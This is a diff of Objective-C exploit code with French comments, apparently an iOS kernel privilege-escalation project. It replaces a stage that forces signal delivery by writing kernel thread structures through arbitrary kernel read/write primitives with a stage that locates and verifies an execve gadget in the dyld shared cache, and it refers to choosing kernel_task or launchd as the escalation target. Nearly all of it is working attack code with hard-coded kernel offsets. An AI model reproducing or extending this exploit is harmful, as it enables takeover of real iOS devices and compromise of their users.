@@ -19,6 +19,7 @@
 #import <signal.h>
 #import <pthread.h>
 #import <sys/ucontext.h>
+#import <dlfcn.h>
 
 // v174 : capture du cadre de signal construit par le noyau.
 static volatile uint64_t v174SP, v174PC, v174MCtx, v174Neon;
@@ -1811,7 +1812,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v175 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v176 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1887,104 +1888,65 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S13 (v175): AUTO-INJECTION sur notre propre thread =====
+        // ===== S14 (v176): le gadget execve du cache partage =====
         //
-        // v174 : pthread_kill renvoie 45 (EOPNOTSUPP), donc aucune livraison
-        // ciblee n'est possible depuis l'espace utilisateur.  On passe donc par
-        // le mecanisme du fork, applique a NOUS-MEMES :
-        //   1. sigaction installe le handler (pose ps_sigact et p_sigcatch)
-        //   2. sigprocmask debloque SIGUSR2 sur notre thread
-        //   3. F2-B arme le bit 30 de uu_siglist (uthread+0xf4) : signal en attente
-        //   4. si rien ne se passe, F2-B arme AST_BSD (thread+0x434) : livraison forcee
-        // Le handler capture alors la geometrie du cadre construit par le noyau.
+        // Le fork vise un gadget execve de dyld, a une distance fixe de dlopen :
+        //     targetTrampoline = targetDlopen + (kRSExecvGadgetUnslid - dlopenUnslid)
+        // avec dlopenUnslid = dlopen - slide.  Sa constante 0x187f4c520 vient d'un
+        // iPhone17,5 : on verifie ici qu'elle existe aussi dans NOTRE cache.
         //
-        // C'est le test du chemin d'injection complet, sans privilege : notre
-        // code tourne dans notre propre processus.  Tout est restaure a la fin.
+        // Lecture uniquement, et cote UTILISATEUR : le cache partage est mape
+        // dans notre processus, donc vm_read_overwrite suffit et ne peut pas
+        // faire paniquer le noyau.  Si l'adresse n'est pas mapee, l'appel
+        // renvoie une erreur propre.
         {
-            struct sigaction sa, oldSa;
-            memset(&sa, 0, sizeof(sa));
-            sa.sa_sigaction = v174SignalHandler;
-            sa.sa_flags = SA_SIGINFO;
-            sigemptyset(&sa.sa_mask);
-            int saRc = sigaction(SIGUSR2, &sa, &oldSa);
-
-            sigset_t unblockSet, oldSet;
-            sigemptyset(&unblockSet);
-            sigaddset(&unblockSet, SIGUSR2);
-            int unRc = sigprocmask(SIG_UNBLOCK, &unblockSet, &oldSet);
-
-            v174Hits = 0;
-            v174SP = 0;
-            v174PC = 0;
-            v174MCtx = 0;
-            v174Neon = 0;
-
-            uint64_t myUthread = thread + 0x5d0;
-            uint64_t slAddr = myUthread + 0xf0;   // qword qui contient 0xf4
-            uint64_t slBase = 0;
-            int slRead = krw_kreadbuf(slAddr, &slBase, sizeof(slBase));
+            uint32_t slide32 = 0;
+            int slRc = krw_kreadbuf(task + 0x644, &slide32, sizeof(slide32));
             b1bOps++;
-            uint64_t slArmed = slBase | (0x40000000ULL << 32);
-            int slW = krw_kwrite64_f2b(slAddr, slArmed);
-            b1bOps++;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S13_SIGLIST read=%d base=%#llx armed=%#llx w=%d "
-                @"sigaction=%d unblock=%d ops=%d",
-                slRead, slBase, slArmed, slW, saRc, unRc, b1bOps]];
+            uint64_t slide = slide32;
 
-            usleep(400000);
-            int hits1 = v174Hits;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S13_PHASE1 hits=%d ops=%d", hits1, b1bOps]];
+            void *dl = dlsym(RTLD_DEFAULT, "dlopen");
+            uint64_t dlopenAddr = (uint64_t)(uintptr_t)dl;
+            uint64_t dlopenUnslid = dlopenAddr - slide;
+            uint64_t gadget = 0x187f4c520ULL + slide;
 
-            uint64_t astAddr = thread + 0x430;    // qword qui contient 0x434
-            uint64_t astBase = 0, astArmed = 0;
-            int astRead = -1, astW = -1;
-            if (hits1 == 0) {
-                astRead = krw_kreadbuf(astAddr, &astBase, sizeof(astBase));
-                b1bOps++;
-                astArmed = astBase | (0x80ULL << 32);
-                astW = krw_kwrite64_f2b(astAddr, astArmed);
-                b1bOps++;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S14_BASE slide_read=%d slide=%#x dlopen=%#llx "
+                @"dlopen_unslid=%#llx gadget=%#llx ops=%d",
+                slRc, slide32, dlopenAddr, dlopenUnslid, gadget, b1bOps]];
+
+            uint32_t insns[8] = {0};
+            vm_size_t got = 0;
+            kern_return_t kr = vm_read_overwrite(mach_task_self(),
+                                                 (vm_address_t)gadget,
+                                                 sizeof(insns),
+                                                 (vm_offset_t)insns, &got);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S14_READ kr=%d octets=%lu", kr, (unsigned long)got]];
+
+            if (kr == KERN_SUCCESS && got == sizeof(insns)) {
+                int nSvc = 0, nMovX0X6 = 0, nMovX1X11 = 0, nMovX16 = 0;
+                for (int i = 0; i < 8; i++) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S14_INSN +%#x=%#010x", i * 4, insns[i]]];
+                    if (insns[i] == 0xd4000001U) nSvc++;
+                    if (insns[i] == 0xaa0603e0U) nMovX0X6++;
+                    if (insns[i] == 0xaa0b03e1U) nMovX1X11++;
+                    if ((insns[i] & 0xffe0001fU) == 0xd2800010U) nMovX16++;
+                }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S13_AST read=%d base=%#llx armed=%#llx w=%d ops=%d",
-                    astRead, astBase, astArmed, astW, b1bOps]];
-                usleep(400000);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S13_PHASE2 hits=%d ops=%d", v174Hits, b1bOps]];
+                    @"S14_MATCH svc=%d mov_x0_x6=%d mov_x1_x11=%d mov_x16=%d",
+                    nSvc, nMovX0X6, nMovX1X11, nMovX16]];
             }
-
-            uint64_t userSP = v174SP;
-            uint64_t frameSP = (userSP - 0x3d0 - 0x80) & ~0xfULL;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S13_HITS hits=%d sp=%#llx pc=%#llx mctx=%#llx neon=%#llx",
-                v174Hits, userSP, v174PC, v174MCtx, v174Neon]];
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S13_GEOM frameSP=%#llx mctx-frameSP=%#llx "
-                @"neon-frameSP=%#llx (fork: 0xa0 / 0x1b0)",
-                frameSP, v174MCtx - frameSP, v174Neon - frameSP]];
-
-            // restauration complete, quoi qu'il arrive
-            if (slRead == KRWStatusOK) {
-                krw_kwrite64_f2b(slAddr, slBase);
-                b1bOps++;
-            }
-            if (astRead == KRWStatusOK) {
-                krw_kwrite64_f2b(astAddr, astBase);
-                b1bOps++;
-            }
-            sigprocmask(SIG_SETMASK, &oldSet, NULL);
-            sigaction(SIGUSR2, &oldSa, NULL);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S13_RESULT hits=%d ops=%d budget=%d",
-                v174Hits, b1bOps, B1B_BUDGET]];
+                @"S14_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v175: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v176: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
